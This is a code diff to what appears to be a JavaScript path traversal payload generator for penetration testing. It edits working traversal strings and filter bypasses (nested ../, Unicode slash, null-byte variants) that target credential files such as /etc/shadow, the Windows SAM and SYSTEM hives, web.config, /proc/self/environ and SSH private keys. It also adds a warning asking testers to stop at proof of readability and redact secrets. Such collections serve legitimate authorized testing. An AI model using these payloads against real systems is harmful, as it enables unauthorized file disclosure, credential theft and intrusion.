@@ -1,5 +1,6 @@
-// Path Traversal Payload Generator - Educational Penetration Testing Tool
-// WARNING: For authorized testing and educational purposes only
+// Path traversal payloads.
+
+const SECRET_FILE = 'Can return password hashes, private keys or passwords. Stop at proof that the file is readable and redact it in your notes.'
 
 const PATH_TRAVERSAL_CATEGORIES = {
   BASIC: 'Basic Traversal',
@@ -38,6 +39,7 @@ const payloads = {
     },
     {
       name: 'Windows SAM file',
+      warning: SECRET_FILE,
       description: 'Access Windows SAM database',
       payload: `..\\..\\..\\Windows\\System32\\config\\SAM`,
       explanation: 'Windows uses backslashes; SAM contains local account password hashes.',
@@ -50,6 +52,7 @@ const payloads = {
     },
     {
       name: 'Linux shadow file',
+      warning: SECRET_FILE,
       description: 'Access /etc/shadow (requires root)',
       payload: `../../../etc/shadow`,
       explanation: '/etc/shadow contains hashed passwords — readable only by root.',
@@ -83,9 +86,9 @@ const payloads = {
     },
     {
       name: '16-bit Unicode encoding',
-      description: 'Unicode backslash bypass',
+      description: 'Unicode slash, an old IIS format',
       payload: `..%u2215`,
-      explanation: 'Unicode forward slash (U+2215) may be decoded to / by some frameworks.',
+      explanation: 'U+2215 looks like a slash. Some decoders turn it into a real one.',
     },
     {
       name: 'Mix of encodings',
@@ -118,7 +121,7 @@ const payloads = {
       name: 'Repeated ../',
       description: 'Nested duplication of traversal',
       payload: `..././..././..././etc/passwd`,
-      explanation: 'After ./ is stripped, ../ remains — bypasses filters removing ./ sequences.',
+      explanation: 'If the filter removes ../ once, the pieces left over join up as ../ again.',
     },
     {
       name: 'Absolute path injection',
@@ -155,18 +158,21 @@ const payloads = {
     },
     {
       name: 'IIS web.config',
+      warning: SECRET_FILE,
       description: 'Read ASP.NET web.config for credentials',
       payload: `..\\web.config`,
       explanation: 'web.config may contain database connection strings and secret keys.',
     },
     {
-      name: 'Windows environment file',
+      name: 'Windows SYSTEM registry hive',
+      warning: SECRET_FILE,
       description: 'Read Windows System32 config',
       payload: `..\\..\\..\\Windows\\System32\\config\\system`,
       explanation: 'System hive contains registry settings including service credentials.',
     },
     {
       name: 'IIS application pool',
+      warning: SECRET_FILE,
       description: 'Application configuration file',
       payload: `..\\..\\inetpub\\wwwroot\\web.config`,
       explanation: 'Application root web.config often contains credentials and secrets.',
@@ -188,6 +194,7 @@ const payloads = {
     },
     {
       name: '/etc/shadow',
+      warning: SECRET_FILE,
       description: 'Password hashes (root required)',
       payload: `../../../etc/shadow`,
       explanation: 'Contains hashed user passwords — only readable by root.',
@@ -200,6 +207,7 @@ const payloads = {
     },
     {
       name: '/proc/self/environ',
+      warning: SECRET_FILE,
       description: 'Process environment variables',
       payload: `../../../proc/self/environ`,
       explanation: 'Environment variables of the running web server process, may include credentials.',
@@ -218,8 +226,9 @@ const payloads = {
     },
     {
       name: 'SSH private key',
+      warning: SECRET_FILE,
       description: "Read user's SSH private key",
-      payload: `../../../home/user/.ssh/id_rsa`,
+      payload: `../../../home/{USER}/.ssh/id_rsa`,
       explanation: "Reading SSH private keys enables passwordless authentication.",
     },
     {
@@ -232,16 +241,16 @@ const payloads = {
 
   NULL_BYTE: [
     {
-      name: 'Null byte to bypass extension',
+      name: 'Null byte with a filter bypass',
       description: 'Terminate path before forced extension',
-      payload: `../../../etc/passwd\x00`,
-      explanation: 'Null byte \\x00 truncates the string before a forced .php or .txt extension.',
+      payload: `..././..././..././etc/passwd%00`,
+      explanation: 'Combines a one-pass ../ filter bypass with a null byte. Null bytes only work on very old software, such as PHP before 5.3.4.',
     },
     {
       name: 'URL encoded null byte',
       description: 'Percent-encoded null byte',
       payload: `../../../etc/passwd%00`,
-      explanation: 'URL-encoded version of null byte — effective when decoded server-side.',
+      explanation: 'The part after the null byte, such as a forced .php, is ignored. Only very old software is affected.',
     },
     {
       name: 'Null byte with extension',
